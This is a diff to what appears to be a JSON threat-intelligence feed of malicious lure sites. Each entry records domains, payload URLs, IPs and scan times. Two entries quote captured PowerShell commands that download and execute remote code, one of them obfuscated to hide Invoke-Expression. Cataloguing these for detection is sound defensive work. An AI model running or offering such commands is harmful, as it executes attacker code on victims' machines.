@@ -1,5 +1,41 @@
 [
   {
+    "UrlDomain": "eldawlia-ups.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/SxUdYBPYrvIj81hQ=a9f5b913ea47b7d2"
+    ],
+    "IP": [
+      "135.181.117.108"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/SxUdYBPYrvIj81hQ=a9f5b913ea47b7d2' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/SxUdYBPYrvIj81hQ=a9f5b913ea47b7d2"
+    ],
+    "ReportId": "cmxsj8tdy079d0oml9uxwrd4v",
+    "ScannedAt": "2026-12-18T05:13:23.956000+00:00"
+  },
+  {
+    "UrlDomain": "bachydyonline.epizy.com",
+    "DeliveryUrl": [
+      "cosmical2049.com"
+    ],
+    "PayloadUrl": [
+      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
+    ],
+    "IP": [
+      "185.27.134.112"
+    ],
+    "Related": [],
+    "Payload": "powershell \"$cvH={$lyb='Invoke-~Expression'-split'\\~'; if($true){&($lyb[0]+$lyb[1])  $(while($true){&('Invoke-'+'RestMethod') ([regex]::Match('9qjateieriot[.]com/h9ux','9qj(.*)9ux').Groups[1].Value);break})}else{}};. $cvH\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxsiuh4u075y0omldnz7awiz",
+    "ScannedAt": "2026-12-18T05:02:14.924000+00:00"
+  },
+  {
     "UrlDomain": "ancilehosting.co.uk",
     "DeliveryUrl": [],
     "PayloadUrl": [],
